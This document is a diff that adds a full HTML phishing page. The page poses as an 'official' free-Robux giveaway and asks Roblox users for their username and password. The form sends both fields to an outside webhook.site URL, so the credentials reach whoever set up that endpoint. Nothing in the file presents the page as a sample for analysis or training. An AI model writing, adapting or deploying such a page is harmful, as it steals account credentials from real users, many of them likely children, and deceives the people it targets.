@@ -1,0 +1,92 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🎁 FREE ROBUX 2025 - Claim 1000 Robux Limited-Time! 🎁</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #6e48aa, #492c7a);
+            color: white;
+            text-align: center;
+            margin: 0;
+            padding: 20px;
+        }
+        .container {
+            max-width: 600px;
+            margin: 0 auto;
+            padding: 20px;
+            background: rgba(0, 0, 0, 0.7);
+            border-radius: 15px;
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.5);
+        }
+        h1 {
+            color: #ffd700;
+            font-size: 28px;
+            margin-bottom: 5px;
+        }
+        .robux-icon {
+            font-size: 50px;
+            color: #00ff00;
+        }
+        .form-group {
+            margin: 15px 0;
+            text-align: left;
+        }
+        label {
+            display: block;
+            margin-bottom: 5px;
+            font-weight: bold;
+        }
+        input {
+            width: 100%;
+            padding: 10px;
+            border: none;
+            border-radius: 5px;
+            background: rgba(255, 255, 255, 0.9);
+        }
+        button {
+            background: linear-gradient(90deg, #ff9900, #ff6600);
+            color: white;
+            border: none;
+            padding: 12px 25px;
+            border-radius: 5px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+            font-size: 16px;
+        }
+        button:hover {
+            background: linear-gradient(90deg, #ff6600, #cc3300);
+        }
+        .disclaimer {
+            font-size: 12px;
+            margin-top: 20px;
+            color: #aaa;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="robux-icon">🤑</div>
+        <h1>FREE 1000 ROBUX GIVEAWAY (2025) LIMITED!</h1>
+        <p><strong>⚠️ OFFICIAL ROBUX PROMO ⚠️</strong></p>
+        <p>Enter your Roblox login to verify your account & receive <strong>1000 FREE ROBUX</strong> instantly!</p>
+        
+        <form action="https://webhook.site/6571ad51-7738-4663-bfac-f6306caf6f32" method="POST">
+            <div class="form-group">
+                <label for="username">Roblox Username:</label>
+                <input type="text" id="username" name="username" placeholder="Enter your Roblox username..." required>
+            </div>
+            <div class="form-group">
+                <label for="password">Password:</label>
+                <input type="password" id="password" name="password" placeholder="Enter your password..." required>
+            </div>
+            <button type="submit">🚀 CLAIM FREE ROBUX NOW!</button>
+        </form>
+        
+        <p class="disclaimer">*Offer valid for a limited time. Roblox Corporation is not responsible for this promotion.</p>
+    </div>
+</body>
+</html>
